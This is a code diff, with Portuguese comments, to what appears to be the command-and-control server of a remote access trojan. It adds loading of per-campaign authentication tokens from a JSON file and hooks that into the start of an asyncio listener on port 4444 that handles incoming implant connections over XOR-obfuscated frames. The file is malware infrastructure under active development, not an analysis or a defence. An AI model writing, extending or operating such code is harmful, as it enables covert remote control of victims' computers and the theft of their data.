@@ -16,11 +16,28 @@ from .crypto import send_frame_async
 
 LISTEN_PORT = 4444
 
-# campanhas aceitas (campanha → token); em campo vem do conf/DB
+# campanhas aceitas (campanha → token).
+# Fonte: /app/conf/campaigns.json (volume docker) ou fallback dev.
+# Formato: {"campanha": "token", ...}
 CAMPAIGNS: dict[str, str] = {
     "dev": "devtoken",
     "acme": "deadbeef01",
 }
+
+
+def load_campaigns(path: str | None = None) -> None:
+    """Carrega/renicia campanhas do arquivo de conf (chamado no boot
+    e pelo endpoint POST /api/campaigns/reload)."""
+    import os
+    path = path or os.environ.get("RATDV_CONF", "/app/conf/campaigns.json")
+    try:
+        with open(path, encoding="utf-8") as f:
+            data = json.load(f)
+        if isinstance(data, dict):
+            CAMPAIGNS.update(data)
+            print(f"[*] campanhas carregadas de {path}: {list(data)}")
+    except FileNotFoundError:
+        print(f"[*] conf de campanhas ausente ({path}) — usando default")
 
 
 async def handle_implant(reader: asyncio.StreamReader,
@@ -147,6 +164,7 @@ def handle_frame(host_id: int, frame: bytes) -> None:
 
 
 async def start_listener(port: int = LISTEN_PORT) -> None:
+    load_campaigns()
     db.init()
     server = await asyncio.start_server(handle_implant, "0.0.0.0", port)
     print(f"[*] listener XOR ativo na porta {port}")
